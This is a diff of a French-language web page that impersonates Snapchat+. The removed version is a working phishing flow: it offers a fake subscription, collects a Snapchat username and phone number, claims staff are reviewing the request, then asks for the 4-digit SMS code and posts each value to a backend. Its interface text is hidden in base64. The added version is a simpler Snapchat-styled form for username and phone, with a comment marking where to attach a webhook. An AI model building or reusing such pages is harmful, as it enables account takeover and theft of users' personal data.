@@ -1,220 +1,159 @@
 <!DOCTYPE html>
 <html lang="fr">
 <head>
-<meta charset="UTF-8">
-<meta name="viewport" content="width=device-width, initial-scale=1">
-<meta name="robots" content="noindex, nofollow">
-<meta name="theme-color" content="#000000">
-<title>Snapchat+</title>
+<meta charset="utf-8" />
+<meta name="viewport" content="width=device-width, initial-scale=1, viewport-fit=cover" />
+<title>Tes infos</title>
 <style>
-:root{--y:#fffc00;--bg:#000;--line:#232323;--txt:#fff;--mut:#8e8e8e;--ko:#ff4d4d}
-*{box-sizing:border-box;margin:0;padding:0}
-html,body{min-height:100%}
-body{display:grid;place-items:center;padding:24px;background:var(--bg);color:var(--txt);overflow-x:hidden;
-  font:16px/1.5 ui-sans-serif,system-ui,-apple-system,"Segoe UI",Roboto,sans-serif;-webkit-font-smoothing:antialiased}
-body::before{content:"";position:fixed;inset:-15% 0 auto 0;height:70vh;pointer-events:none;filter:blur(12px);
-  background:radial-gradient(ellipse at 50% 0,rgba(255,252,0,.22),rgba(255,252,0,.05) 45%,transparent 70%);
-  animation:glow 6s ease-in-out infinite}
-@keyframes glow{50%{opacity:.5}}
-.card{position:relative;width:100%;max-width:400px;padding:30px 26px 26px;border-radius:28px;text-align:center;overflow:hidden;
-  background:linear-gradient(180deg,#141414,#090909);border:1px solid var(--line);
-  box-shadow:0 40px 90px -40px rgba(255,252,0,.35),inset 0 1px 0 rgba(255,255,255,.04);
-  animation:pop .5s cubic-bezier(.2,.9,.25,1) both}
-@keyframes pop{from{opacity:0;transform:translateY(18px) scale(.96)}}
-.top{display:flex;flex-direction:column;align-items:center;gap:10px;margin-bottom:22px}
-.logo{position:relative;display:block;width:74px;height:74px;border-radius:19px;overflow:hidden;
-  background:#141414;animation:float 4.5s ease-in-out infinite;
-  filter:drop-shadow(0 0 16px rgba(255,170,30,.3))}
-.logo img{display:block;width:100%;height:100%;object-fit:contain;padding:13px}
-@keyframes float{50%{transform:translateY(-9px) rotate(-3deg)}}
-.brand{font-size:14px;font-weight:800;letter-spacing:.18em;text-transform:uppercase;color:var(--y)}
-h1{font-size:23px;line-height:1.2;letter-spacing:-.02em;margin-bottom:8px}
-p{color:var(--mut);font-size:14.5px;margin-bottom:20px}
-.step{display:none}
-.step.on{display:block;animation:in .42s cubic-bezier(.2,.9,.25,1) both}
-@keyframes in{from{opacity:0;transform:translateY(12px) scale(.985)}}
-.opts{display:flex;flex-direction:column;gap:10px}
-.opt,.act{width:100%;padding:15px;border-radius:999px;font:600 15.5px/1 inherit;cursor:pointer;
-  background:var(--y);color:#000;border:1px solid var(--y);
-  transition:transform .18s,box-shadow .18s,background .18s,color .18s}
-.opt{background:transparent;color:var(--txt);border-color:var(--line)}
-.opt:hover{background:var(--y);color:#000;border-color:var(--y);transform:translateY(-2px);box-shadow:0 12px 28px -12px rgba(255,252,0,.7)}
-.act:hover{transform:translateY(-2px);box-shadow:0 14px 34px -14px rgba(255,252,0,.9)}
-.act:active,.opt:active{transform:scale(.97)}
-.act:disabled{opacity:.45;cursor:default;transform:none;box-shadow:none}
-input{width:100%;padding:15px 16px;margin-bottom:10px;border-radius:16px;border:1px solid var(--line);
-  background:#0b0b0b;color:var(--txt);font-size:16px;text-align:center;outline:none;
-  transition:border-color .2s,box-shadow .2s}
-input::placeholder{color:#5c5c5c}
-input:focus{border-color:var(--y);box-shadow:0 0 0 3px rgba(255,252,0,.14)}
-input#code{font-size:22px;font-weight:700;letter-spacing:.5em;text-indent:.5em}
-.err{color:var(--ko);font-size:13.5px;min-height:19px;margin-top:12px}
-.spin{width:34px;height:34px;margin:0 auto 16px;border-radius:50%;border:3px solid #262626;
-  border-top-color:var(--y);animation:r .9s linear infinite}
-@keyframes r{to{transform:rotate(360deg)}}
-.mark{width:62px;height:62px;margin:0 auto 14px;border-radius:50%;display:grid;place-items:center;
-  font-size:26px;font-weight:800;animation:burst .6s cubic-bezier(.2,1.4,.3,1) both}
-.mark.ok{background:var(--y);color:#000;box-shadow:0 0 0 10px rgba(255,252,0,.1),0 0 40px rgba(255,252,0,.5)}
-.mark.ok::after{content:"\2713"}
-.mark.ko{background:rgba(255,77,77,.12);color:var(--ko);box-shadow:0 0 0 10px rgba(255,77,77,.06)}
-.mark.ko::after{content:"\00D7"}
-@keyframes burst{from{transform:scale(.3);opacity:0}}
-.reset{display:inline-block;margin-top:4px;color:var(--mut);font-size:13px;cursor:pointer;
-  text-decoration:underline;text-underline-offset:3px}
-.reset:hover{color:var(--y)}
-@media (prefers-reduced-motion:reduce){*{animation:none!important;transition:none!important}}
+  /* ============================================================
+     Couleurs Snapchat. À CHANGER :
+     - --snap : le jaune (fond + bouton)
+     - le logo : colle ton base64 dans <img src="">
+     - le titre / sous-titre : dans le HTML plus bas
+     ============================================================ */
+  :root{
+    --snap:#fffc00;                /* jaune Snapchat */
+    --snap-deep:#f5e800;           /* jaune un peu plus profond (ombres/hover) */
+    --ink:#0b0b0c;
+    --muted:#6b6b72;
+    --card:#ffffff;
+    --field:#f3f3f5;
+    --field-focus:#ffffff;
+    --line:#e6e6ea;
+    --ease:cubic-bezier(.22,1,.36,1);
+    --font:-apple-system,BlinkMacSystemFont,"Segoe UI",Roboto,Helvetica,Arial,sans-serif;
+  }
+  *{ box-sizing:border-box; margin:0; padding:0; }
+  html,body{ height:100%; }
+  body{
+    font-family:var(--font); color:var(--ink); background:var(--snap);
+    display:flex; min-height:100svh; padding:24px;
+    -webkit-font-smoothing:antialiased; text-rendering:optimizeLegibility;
+  }
+
+  .card{
+    position:relative; margin:auto; width:100%; max-width:400px;
+    background:var(--card); border-radius:28px;
+    padding:42px 32px 30px; text-align:center;
+    box-shadow:0 24px 70px rgba(80,76,0,.28), 0 2px 0 rgba(0,0,0,.03);
+    animation:enter .8s var(--ease) both;
+  }
+  @keyframes enter{ from{ opacity:0; transform:translateY(18px) scale(.985) } to{ opacity:1; transform:none } }
+
+  .logo-wrap{ margin-bottom:22px; }
+  .logo{ height:66px; width:auto; display:inline-block; }
+  .logo-fallback{
+    width:66px; height:66px; margin:0 auto; border-radius:20px;
+    background:var(--snap); border:2px solid var(--ink);
+  }
+
+  h1{ font-size:25px; font-weight:800; letter-spacing:-.02em; margin-bottom:6px; }
+  .sub{ color:var(--muted); font-size:14px; margin-bottom:30px; }
+
+  .field{ position:relative; margin-bottom:14px; text-align:left; }
+  .field input{
+    width:100%; font-family:inherit; font-size:16px; color:var(--ink);
+    background:var(--field); border:2px solid transparent; border-radius:16px;
+    padding:22px 18px 10px; outline:none;
+    transition:background .3s var(--ease), border-color .3s var(--ease), box-shadow .3s var(--ease);
+  }
+  .field input::placeholder{ color:transparent; }
+  .field label{
+    position:absolute; left:18px; top:18px; color:var(--muted); font-size:16px;
+    pointer-events:none; transition:all .24s var(--ease);
+  }
+  .field input:focus{
+    background:var(--field-focus); border-color:var(--ink);
+    box-shadow:0 0 0 5px color-mix(in srgb,var(--snap) 60%, transparent);
+  }
+  .field input:focus + label,
+  .field input:not(:placeholder-shown) + label{
+    top:8px; font-size:11px; letter-spacing:.06em; text-transform:uppercase; color:var(--ink);
+  }
+  .field.invalid input{ border-color:#ef4444; box-shadow:0 0 0 5px rgba(239,68,68,.16); }
+  .field.invalid label{ color:#ef4444; }
+
+  .btn{
+    width:100%; font-family:inherit; font-size:16px; font-weight:800; cursor:pointer;
+    color:var(--ink); background:var(--snap); border:none; border-radius:16px;
+    padding:18px 20px; margin-top:12px;
+    display:flex; align-items:center; justify-content:center; gap:9px;
+    box-shadow:0 10px 26px rgba(170,165,0,.5);
+    transition:transform .35s var(--ease), box-shadow .35s var(--ease), background .2s;
+  }
+  .btn:hover{ transform:translateY(-2px); background:var(--snap-deep); box-shadow:0 16px 36px rgba(170,165,0,.6); }
+  .btn:active{ transform:translateY(0); }
+  .btn .arrow{ transition:transform .35s var(--ease); }
+  .btn:hover .arrow{ transform:translateX(5px); }
+
+  .legal{ color:var(--muted); font-size:11.5px; margin-top:18px; line-height:1.5; }
+
+  .done{ display:none; }
+  .done.show{ display:block; animation:enter .6s var(--ease) both; }
+  .done .check{
+    width:66px; height:66px; margin:0 auto 18px; border-radius:50%;
+    background:var(--snap); border:2px solid var(--ink);
+    display:grid; place-items:center; color:var(--ink); font-size:30px; font-weight:800;
+  }
+
+  @media (prefers-reduced-motion:reduce){ *{ animation:none !important; } }
 </style>
 </head>
 <body>
-<div class="card">
-  <div class="top">
-    <span class="logo"><img src="https://cdn.discordapp.com/attachments/1577668421116764251/1578474165483217087/plus.png?ex=6b14541f&is=6b13029f&hm=10f2c1465b68b328597d6cdd2c2461dd7573ab562339b4c19030c491b342b6f5&" alt="Snapchat+"></span>
-    <div class="brand" data-t="brand"></div>
+  <div class="card">
+
+    <!-- ========= FORMULAIRE ========= -->
+    <div id="view-form">
+      <div class="logo-wrap">
+        <!-- LOGO : colle ton base64 dans src="https://encrypted-tbn0.gstatic.com/images?q=tbn:ANd9GcS83BzT79rNeuaYqENTniENwQgf_yyBl-UdThUumEZfYA&s"  (ex: src="data:image/png;base64,iVBOR...") -->
+        <img class="logo" id="logo" alt="" src="https://link.snapchat.com/plus/plus.png" onerror="this.outerHTML='&lt;div class=&quot;logo-fallback&quot;&gt;&lt;/div&gt;'" />
+      </div>
+
+      <!-- TITRE + SOUS-TITRE : change ces 2 lignes -->
+      <h1>Tes infos</h1>
+      <p class="sub">Pseudo et numéro.</p>
+
+      <form id="signup" novalidate>
+        <div class="field">
+          <input type="text" id="username" placeholder=" " autocomplete="username" />
+          <label for="username">Pseudo</label>
+        </div>
+        <div class="field">
+          <input type="tel" id="phone" placeholder=" " inputmode="tel" autocomplete="tel" />
+          <label for="phone">Numéro de téléphone</label>
+        </div>
+        <button type="submit" class="btn">Continuer <span class="arrow">→</span></button>
+        <p class="legal">En continuant, tu acceptes d'être contacté à ce numéro.</p>
+      </form>
+    </div>
+
+    <!-- ========= CONFIRMATION ========= -->
+    <div class="done" id="view-done">
+      <div class="check">✓</div>
+      <h1>C'est bon.</h1>
+      <p class="sub" style="margin-bottom:0">Tes infos ont bien été enregistrées.</p>
+    </div>
+
   </div>
 
-  <section class="step" data-step="duration">
-    <h1 data-t="s2"></h1>
-    <p data-s="s2"></p>
-    <div class="opts">
-      <button class="opt" data-v="3" data-t="d3m"></button>
-      <button class="opt" data-v="6" data-t="d6m"></button>
-      <button class="opt" data-v="12" data-t="d12m"></button>
-    </div>
-  </section>
-
-  <section class="step" data-step="phone">
-    <h1 data-t="s3"></h1>
-    <p data-s="s3"></p>
-    <input id="snap" type="text" data-p="phSnap" autocomplete="off">
-    <input id="phone" type="tel" data-p="phPhone" autocomplete="tel">
-    <button class="act" id="b-phone" data-t="cta1"></button>
-  </section>
-
-  <section class="step" data-step="wait">
-    <div class="spin"></div>
-    <h1 data-t="s4"></h1>
-    <p data-s="s4"></p>
-  </section>
-
-  <section class="step" data-step="review">
-    <div class="spin"></div>
-    <h1 data-t="s5"></h1>
-    <p data-s="s5"></p>
-  </section>
-
-  <section class="step" data-step="code">
-    <h1 data-t="s6"></h1>
-    <p data-s="s6"></p>
-    <input id="code" type="text" maxlength="4" inputmode="numeric" data-p="phCode" autocomplete="one-time-code">
-    <button class="act" id="b-code" data-t="cta2"></button>
-  </section>
-
-  <section class="step" data-step="ok">
-    <div class="mark ok"></div>
-    <h1 data-t="s7"></h1>
-    <p data-s="s7"></p>
-    <a class="reset" id="reset2" data-t="reset2"></a>
-  </section>
-
-  <section class="step" data-step="ko">
-    <div class="mark ko"></div>
-    <h1 data-t="s8"></h1>
-    <p data-s="s8"></p>
-    <a class="reset" id="reset" data-t="reset"></a>
-  </section>
-
-  <div class="err" id="err"></div>
-</div>
-
 <script>
-const T={
-  brand:"U25hcGNoYXQr",
-  s2:"Q2hvaXNpcyB0YSBkdXLDqWUKMywgNiBvdSAxMiBtb2lzLg==",
-  s3:"VGVzIGluZm9zClBzZXVkbyBldCBudW3DqXJvLg==",
-  s4:"RGVtYW5kZSBlbnZvecOpZQpVbiBzdGFmZiByw6lwb25kcmEgw6AgdGEgZGVtYW5kZQ==",
-  s5:"VsOpcmlmaWNhdGlvbgpDb250csO0bGUgZW4gY291cnMu",
-  s6:"VG9uIGNvZGUKU2Fpc2lzIGxlIGNvZGUgcmXDp3Uu",
-  s7:"VmFsaWTDqQpBY3RpdmF0aW9uIGVuIGNvdXJzLg==",
-  s8:"UmVmdXPDqQpEZW1hbmRlIG5vbiB2YWxpZMOpZQ==",
-  d3m:"MyBtb2lz",
-  d6m:"NiBtb2lz",
-  d12m:"MSBhbg==",
-  phSnap:"UHNldWRvIFNuYXBjaGF0",
-  phPhone:"MDYgMTIgMzQgNTYgNzg=",
-  phCode:"Q29kZSByZcOndQ==",
-  cta1:"Q29udGludWVy",
-  cta2:"VmFsaWRlcg==",
-  reset:"UmVjb21tZW5jZXI=",
-  reset2:"UmVjb21tZW5jZXI="
-};
-const dec=(s)=>decodeURIComponent(escape(atob(s)));
-for(const k in T){
-  const [a,b]=dec(T[k]).split("\n");
-  document.querySelectorAll('[data-t="'+k+'"]').forEach(e=>e.textContent=a);
-  document.querySelectorAll('[data-s="'+k+'"]').forEach(e=>e.textContent=b||"");
-  document.querySelectorAll('[data-p="'+k+'"]').forEach(e=>e.placeholder=a);
-}
-
-const $=(id)=>document.getElementById(id);
-const steps=[...document.querySelectorAll(".step")].map(s=>s.dataset.step);
-const show=(n)=>steps.forEach(s=>document.querySelector('[data-step="'+s+'"]').classList.toggle("on",s===n));
-const setErr=(m)=>($("err").textContent=m||"");
-let pid=null,timer=null,duration=null;
-
-document.querySelectorAll(".opt").forEach(b=>b.onclick=()=>{duration=b.dataset.v;show("phone")});
-$("code").addEventListener("input",(e)=>{e.target.value=e.target.value.replace(/\D/g,"").slice(0,4)});
-
-async function api(url,body){
-  const r=await fetch(url,body?{method:"POST",headers:{"Content-Type":"application/json"},body:JSON.stringify(body)}:undefined);
-  const data=await r.json().catch(()=>({}));
-  if(!r.ok)throw Object.assign(new Error(data.error||"Erreur"),{status:r.status});
-  return data;
-}
-
-function apply(s){
-  setErr("");
-  if(s==="pending")show("wait");
-  else if(s==="code_sent")show("code");
-  else if(s==="review")show("review");
-  else if(s==="validated"){stop();show("ok")}
-  else if(s==="refused"){stop();localStorage.removeItem("pid");show("ko")}
-}
-
-function stop(){clearInterval(timer);timer=null}
-function poll(){
-  stop();
-  const tick=async()=>{
-    try{
-      const {status}=await api("/api/status/"+pid);
-      const focused=document.activeElement===$("code");
-      if(!(status==="code_sent"&&focused))apply(status);
-    }catch(e){if(e.status===404){stop();localStorage.removeItem("pid");show("phone")}}
-  };
-  tick();timer=setInterval(tick,3000);
-}
-
-$("b-phone").onclick=async()=>{
-  setErr("");$("b-phone").disabled=true;
-  try{
-    const d=await api("/api/register",{phone:$("phone").value,snap:$("snap").value,duration});
-    pid=d.id;localStorage.setItem("pid",pid);apply(d.status);poll();
-  }catch(e){setErr(e.message)}
-  $("b-phone").disabled=false;
-};
-
-$("b-code").onclick=async()=>{
-  setErr("");$("b-code").disabled=true;
-  try{const d=await api("/api/code",{id:pid,code:$("code").value});$("code").value="";apply(d.status)}
-  catch(e){setErr(e.message)}
-  $("b-code").disabled=false;
-};
-
-const reset=()=>{localStorage.removeItem("pid");stop();duration=null;show("duration");setErr("")};
-$("reset").onclick=reset;$("reset2").onclick=reset;
-[["phone","b-phone"],["code","b-code"]].forEach(([i,b])=>$(i).addEventListener("keydown",e=>e.key==="Enter"&&$(b).click()));
-
-pid=localStorage.getItem("pid");
-if(pid)poll();else show("duration");
+(function(){
+  "use strict";
+  var form = document.getElementById('signup');
+  var u = document.getElementById('username');
+  var p = document.getElementById('phone');
+  function mark(el, bad){ el.closest('.field').classList.toggle('invalid', bad); return !bad; }
+  [u,p].forEach(function(el){ el.addEventListener('input', function(){ el.closest('.field').classList.remove('invalid'); }); });
+  form.addEventListener('submit', function(e){
+    e.preventDefault();
+    var okU = mark(u, u.value.trim().length < 2);
+    var okP = mark(p, p.value.replace(/\D/g,'').length < 6);
+    if(!okU || !okP) return;
+    document.getElementById('view-form').style.display = 'none';
+    document.getElementById('view-done').classList.add('show');
+    // shortcut: aucun envoi pour l'instant — brancher ici l'appel réseau (webhook/API) quand décidé
+  });
+})();
 </script>
 </body>
 </html>
